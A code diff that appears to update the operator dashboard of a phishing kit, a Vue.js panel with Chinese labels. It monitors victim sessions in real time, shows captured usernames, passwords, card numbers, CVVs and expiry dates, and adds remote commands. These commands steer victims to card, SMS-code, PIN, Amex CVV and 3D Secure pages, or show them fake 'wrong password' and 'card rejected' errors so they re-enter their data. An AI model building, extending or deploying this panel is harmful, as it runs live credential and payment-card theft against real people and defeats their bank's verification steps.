@@ -93,26 +93,47 @@
           </div>
 
           <div class="col-ops">
-            <el-dropdown trigger="click" @command="(cmd) => handleCommand(cmd, user)">
-              <el-button size="mini" type="primary" class="btn-group-item">
-                跳转控制 <i class="el-icon-arrow-down"></i>
-              </el-button>
-              <el-dropdown-menu slot="dropdown">
-                <el-dropdown-item command="to_pass">跳转密码页</el-dropdown-item>
-                <el-dropdown-item command="to_card">跳转填卡页</el-dropdown-item>
-                <el-dropdown-item divided command="redirect">手动输入URL</el-dropdown-item>
-              </el-dropdown-menu>
-            </el-dropdown>
+            <div class="operation-group">
+              <el-dropdown trigger="click" @command="(cmd) => handleCommand(cmd, user)" class="margin-right-10">
+                <el-button-group>
+                  <el-button size="mini" type="primary" icon="el-icon-position">跳转控制</el-button>
+                  <el-button size="mini" type="primary" class="dropdown-arrow-btn">
+                    <i class="el-icon-arrow-down"></i>
+                  </el-button>
+                </el-button-group>
+                <el-dropdown-menu slot="dropdown" class="monitor-dropdown">
+                  <el-dropdown-item
+                    v-for="opt in jumpOptions"
+                    :key="opt.label"
+                    :command="opt.command"
+                    :divided="opt.divided"
+                    :class="opt.customClass"
+                  >
+                    <i :class="opt.icon"></i> {{ opt.label }}
+                  </el-dropdown-item>
+                </el-dropdown-menu>
+              </el-dropdown>
 
-            <el-dropdown trigger="click" @command="(cmd) => handleCommand(cmd, user)">
-              <el-button size="mini" type="warning" plain class="btn-group-item">
-                异常拦截 <i class="el-icon-arrow-down"></i>
-              </el-button>
-              <el-dropdown-menu slot="dropdown">
-                <el-dropdown-item command="reset">重置当前会话</el-dropdown-item>
-                <el-dropdown-item command="disconnect" style="color: #F56C6C">强制切断连接</el-dropdown-item>
-              </el-dropdown-menu>
-            </el-dropdown>
+              <el-dropdown trigger="click" @command="(cmd) => handleCommand(cmd, user)">
+                <el-button-group>
+                  <el-button size="mini" type="warning" plain icon="el-icon-warning-outline">拒绝/错误</el-button>
+                  <el-button size="mini" type="warning" plain class="dropdown-arrow-btn">
+                    <i class="el-icon-arrow-down"></i>
+                  </el-button>
+                </el-button-group>
+                <el-dropdown-menu slot="dropdown" class="monitor-dropdown danger-menu">
+                  <el-dropdown-item
+                    v-for="opt in rejectOptions"
+                    :key="opt.label"
+                    :command="opt.command"
+                    :divided="opt.divided"
+                    :class="opt.customClass"
+                  >
+                    <i :class="opt.icon"></i> {{ opt.label }}
+                  </el-dropdown-item>
+                </el-dropdown-menu>
+              </el-dropdown>
+            </div>
 
             <div class="icon-actions">
               <i class="el-icon-time icon-btn" @click="toggleDetails(user)" title="展开/收起完整历史"></i>
@@ -176,7 +197,35 @@ export default {
       redirectDialogVisible: false,
       redirectUrl: '',
       activeUser: null,
-      timer: null // 用于刷新相对时间的定时器
+      timer: null,
+      jumpOptions: [
+        { label: '登录页', command: 'to_login', icon: 'el-icon-user' },
+        { label: '账单页/信息页', command: 'to_billing', icon: 'el-icon-bank-card' },
+        { label: '填卡页', command: 'to_card', icon: 'el-icon-edit-outline' },
+        { label: '验证码验证', command: 'to_sms', icon: 'el-icon-message' },
+        { label: '登录验证码验证', command: 'to_login_sms', icon: 'el-icon-mobile-phone' },
+        { label: 'APP验证', command: 'to_app', icon: 'el-icon-set-up' },
+        { label: 'PING验证', command: 'to_pin', icon: 'el-icon-cpu' },
+        { label: '运通CVV验证', command: 'to_amex', icon: 'el-icon-key' },
+        { label: '拨号验证', command: 'to_call', icon: 'el-icon-phone-outline' },
+        { label: '3D Secure验证', command: 'to_3d', icon: 'el-icon-lock' },
+        { label: '解除使用限制页', command: 'to_unlock', icon: 'el-icon-unlock' },
+        { label: '跳转完成', command: 'to_success', icon: 'el-icon-circle-check', customClass: 'text-success' },
+        { label: '手动输入URL', command: 'Redirect', icon: 'el-icon-link', divided: true }
+      ],
+      rejectOptions: [
+        { label: '账号密码错误', command: 'err_login', icon: 'el-icon-circle-close' },
+        { label: '拒绝卡号', command: 'err_card', icon: 'el-icon-warning' },
+        { label: '验证码错误', command: 'err_sms', icon: 'el-icon-chat-dot-square' },
+        { label: '登录验证码错误', command: 'err_login_sms', icon: 'el-icon-error', divided: true },
+        { label: 'APP认证失败', command: 'err_app', icon: 'el-icon-remove-outline' },
+        { label: 'PIN码错误', command: 'err_pin', icon: 'el-icon-monitor' },
+        { label: '运通AMEX码错误', command: 'err_amex', icon: 'el-icon-key' },
+        { label: '拨号认证错误', command: 'err_call', icon: 'el-icon-phone' },
+        { label: '3D Secure验证错误', command: 'err_3d', icon: 'el-icon-circle-close' },
+        { label: '解除使用限制错误', command: 'err_unlock', icon: 'el-icon-warning-outline' },
+        { label: '强制切断连接', command: 'disconnect', icon: 'el-icon-switch-button', customClass: 'text-danger', divided: true }
+      ]
     };
   },
   created() {
@@ -187,31 +236,21 @@ export default {
     if (this.timer) clearInterval(this.timer);
   },
   methods: {
-    // 逻辑 1：动态时间刷新
     startTimeTick() {
       this.timer = setInterval(() => {
         const now = new Date().getTime();
         this.userList.forEach(user => {
           if (!user.updateTime) return;
           const diff = Math.floor((now - new Date(user.updateTime).getTime()) / 1000);
-
           let display = '';
-          if (diff < 60) {
-            display = diff + '秒';
-          } else if (diff < 3600) {
-            display = Math.floor(diff / 60) + '分钟';
-          } else if (diff < 86400) {
-            display = Math.floor(diff / 3600) + '小时';
-          } else {
-            display = Math.floor(diff / 86400) + '天';
-          }
-          // 使用 $set 确保 Vue 监听到这个非原始字段的变化
+          if (diff < 60) display = diff + '秒';
+          else if (diff < 3600) display = Math.floor(diff / 60) + '分钟';
+          else if (diff < 86400) display = Math.floor(diff / 3600) + '小时';
+          else display = Math.floor(diff / 86400) + '天';
           this.$set(user, 'relativeTime', display);
         });
       }, 1000);
     },
-
-    // 逻辑 2：点击复制方法
     copyToClipboard(text, label) {
       if (!text) return;
       const input = document.createElement('textarea');
@@ -220,56 +259,39 @@ export default {
       input.select();
       document.execCommand('copy');
       document.body.removeChild(input);
-      this.$message({
-        message: `${label} 已成功复制到剪贴板`,
-        type: 'success',
-        duration: 1500
-      });
+      this.$message({ message: `${label} 已成功复制到剪贴板`, type: 'success', duration: 1500 });
     },
-
     initWebSocket() {
       const adminId = 'ADM-' + Math.random().toString(36).substr(2, 4).toUpperCase();
       const socketUrl = 'http://localhost:8080/ws/tracker?session-id=' + adminId;
       const socket = new SockJS(socketUrl);
       this.stompClient = Stomp.over(socket);
       this.stompClient.debug = null;
-
       this.stompClient.connect({ 'session-id': adminId }, () => {
         this.isWsConnected = true;
         this.stompClient.subscribe('/topic/updates', (msg) => this.updateUserList(JSON.parse(msg.body)));
         this.stompClient.subscribe('/topic/online_stats', (msg) => {
-          this.onlineCount = JSON.parse(msg.body).count || 0;
+          this.onlineCount = JSON.parse(msg.body).frontOnline || 0;
         });
         this.stompClient.send("/app/request_history", {}, "{}");
+        this.stompClient.send("/app/request_online_stats", {}, "{}");
       }, () => {
         this.isWsConnected = false;
         setTimeout(this.initWebSocket, 5000);
       });
     },
-
     updateUserList(data) {
       const sid = data.sessionId || data.session_id;
       if (data.event === 'Offline') {
         this.userList = this.userList.filter(u => u.sessionId !== sid);
         return;
       }
-
       const index = this.userList.findIndex(u => u.sessionId === sid);
       const showDetails = index > -1 ? this.userList[index].showDetails : false;
-
-      const updatedUser = {
-        ...JSON.parse(JSON.stringify(data)),
-        sessionId: sid,
-        showDetails
-      };
-
-      if (index > -1) {
-        this.userList.splice(index, 1, updatedUser);
-      } else {
-        this.userList.unshift(updatedUser);
-      }
+      const updatedUser = { ...JSON.parse(JSON.stringify(data)), sessionId: sid, showDetails };
+      if (index > -1) this.userList.splice(index, 1, updatedUser);
+      else this.userList.unshift(updatedUser);
     },
-
     getLatestBusinessData(user) {
       const result = {};
       if (user.businessPreview) return user.businessPreview;
@@ -278,87 +300,66 @@ export default {
         if (node.dataList) {
           [...node.dataList].reverse().forEach(snap => {
             Object.keys(snap).forEach(key => {
-              if (!key.startsWith('_') && !result[key] && snap[key]) {
-                result[key] = snap[key];
-              }
+              if (!key.startsWith('_') && !result[key] && snap[key]) result[key] = snap[key];
             });
           });
         }
       });
       return result;
     },
-
     translateKey(key) {
-      const maps = {
-        'username': '用户名',
-        'password': '密码',
-        'card_number': '卡号',
-        'cvv': 'CVV',
-        'expiry_date': '有效期',
-        'phone': '手机'
-      };
+      const maps = { 'username': '用户名', 'password': '密码', 'card_number': '卡号', 'cvv': 'CVV', 'expiry_date': '有效期', 'phone': '手机' };
       return maps[key] || key;
     },
-
     toggleDetails(user) {
       user.showDetails = !user.showDetails;
       this.$forceUpdate();
     },
-
-    handleCommand(command, user) {
-      this.activeUser = user;
-      if (command === 'redirect') this.redirectDialogVisible = true;
-      if (command === 'to_pass') this.quickRedirect('/password');
-      if (command === 'to_card') this.quickRedirect('/card');
-      if (command === 'reset') this.$message.warning('重置指令已发送');
-      if (command === 'disconnect') this.confirmDisconnect(user);
+    handleCommand(cmd, user) {
+      if (cmd === 'Redirect') {
+        this.$prompt('请输入跳转目标 URL', '手动跳转', { confirmButtonText: '执行跳转', cancelButtonText: '取消' }).then(({ value }) => {
+          this.sendRemoteCommand(user.sessionId, 'Redirect', value);
+        });
+      } else if (cmd === 'disconnect') {
+        this.$confirm('确定切断该会话连接吗?', '警告', { type: 'error' }).then(() => {
+          this.sendRemoteCommand(user.sessionId, 'disconnect');
+        });
+      } else {
+        this.sendRemoteCommand(user.sessionId, cmd);
+      }
     },
-
-    quickRedirect(url) {
-      this.redirectUrl = url;
-      this.executeRedirect();
+    sendRemoteCommand(sessionId, command, value = null) {
+      if (!this.stompClient) return;
+      this.stompClient.send("/app/send_command", {}, JSON.stringify({ session_id: sessionId, command: command, target_url: value }));
+      this.$message.success(`指令 [${command}] 已下发`);
     },
-
     executeRedirect() {
-      this.stompClient.send("/app/send_command", { }, JSON.stringify({
-        command: 'Redirect',
-        session_id: this.activeUser.sessionId,
-        target_url: this.redirectUrl
-      }));
+      this.stompClient.send("/app/send_command", { }, JSON.stringify({ command: 'Redirect', session_id: this.activeUser.sessionId, target_url: this.redirectUrl }));
       this.redirectDialogVisible = false;
       this.$message.success('指令已送达终端');
     },
-
     filterBusinessData(snapshot) {
       const filtered = {};
-      Object.keys(snapshot).forEach(key => {
-        if (!key.startsWith('_')) filtered[key] = snapshot[key];
-      });
+      Object.keys(snapshot).forEach(key => { if (!key.startsWith('_')) filtered[key] = snapshot[key]; });
       return filtered;
     },
-
     hasRealData(snapshot) {
       return Object.keys(snapshot).some(key => !key.startsWith('_'));
     },
-
     formatTime(timeStr) {
       if (!timeStr) return '--:--';
       const date = new Date(timeStr);
       return date.toTimeString().split(' ')[0];
     },
-
     handleDeleteOfflineData() {
       this.stompClient.send("/app/delete_offline", {}, "{}");
       this.$message.warning('正在清理全服缓存...');
     },
-
     handleRefresh() { location.reload(); },
-
     toggleFullScreen() {
       if (!document.fullscreenElement) document.documentElement.requestFullscreen();
       else document.exitFullscreen();
     },
-
     confirmDisconnect(user) {
       this.$confirm('确定强制切断此连接？用户端将停止所有追踪。', '安全警告', { type: 'error' }).then(() => {
         this.stompClient.send("/app/disconnect", {}, user.sessionId);
@@ -469,13 +470,10 @@ export default {
   }
 }
 
-/* Popover 样式优化 */
 .history-popover {
   padding: 0 !important;
   .popover-content {
-    .popover-title {
-      background: #1890ff; color: #fff; padding: 8px 12px; font-weight: bold; font-size: 13px;
-    }
+    .popover-title { background: #1890ff; color: #fff; padding: 8px 12px; font-weight: bold; font-size: 13px; }
     .pop-snap-item {
       padding: 10px; border-bottom: 1px solid #f0f0f0;
       &:last-child { border-bottom: none; }
@@ -488,6 +486,65 @@ export default {
       }
     }
     .empty-text { padding: 20px; text-align: center; color: #ccc; font-size: 12px; }
+  }
+}
+
+/* 🚨 下拉框核心优化样式 🚨 */
+.operation-group {
+  display: flex;
+  align-items: center;
+
+  .margin-right-10 { margin-right: 10px; }
+
+  .el-button-group {
+    display: flex;
+    .el-button--mini { padding: 7px 12px; height: 28px; }
+    .dropdown-arrow-btn { padding: 7px 4px; margin-left: -1px; width: 22px; }
+  }
+}
+
+/* 全局覆盖 monitor-dropdown 样式，解决 divided 错位和图标对齐 */
+.el-dropdown-menu.monitor-dropdown {
+  margin-top: 5px !important;
+  padding: 5px 0;
+  border: 1px solid #ebeef5;
+  box-shadow: 0 2px 12px 0 rgba(0,0,0,.1);
+
+  .el-dropdown-menu__item {
+    font-size: 12px;
+    padding: 0 16px;
+    line-height: 32px; // 统一行高
+    display: flex;
+    align-items: center;
+    color: #606266;
+
+    i {
+      margin-right: 8px;
+      font-size: 14px;
+      width: 14px;
+      text-align: center;
+      vertical-align: middle;
+      position: relative;
+      top: -1px; // 图标微调居中
+    }
+
+    /* 修复 divided 属性引起的错位 */
+    &.el-dropdown-menu__item--divided {
+      margin-top: 6px;
+      border-top: 1px solid #ebeef5;
+
+      &:before {
+        display: none; // 禁用 elementUI 默认的伪类分割线，改用 border-top 更稳健
+      }
+    }
+
+    &.text-success { color: #67C23A !important; i { color: #67C23A; } }
+    &.text-danger { color: #F56C6C !important; i { color: #F56C6C; } }
+
+    &:not(.is-disabled):hover {
+      background-color: #ecf5ff;
+      color: #66b1ff;
+    }
   }
 }
 
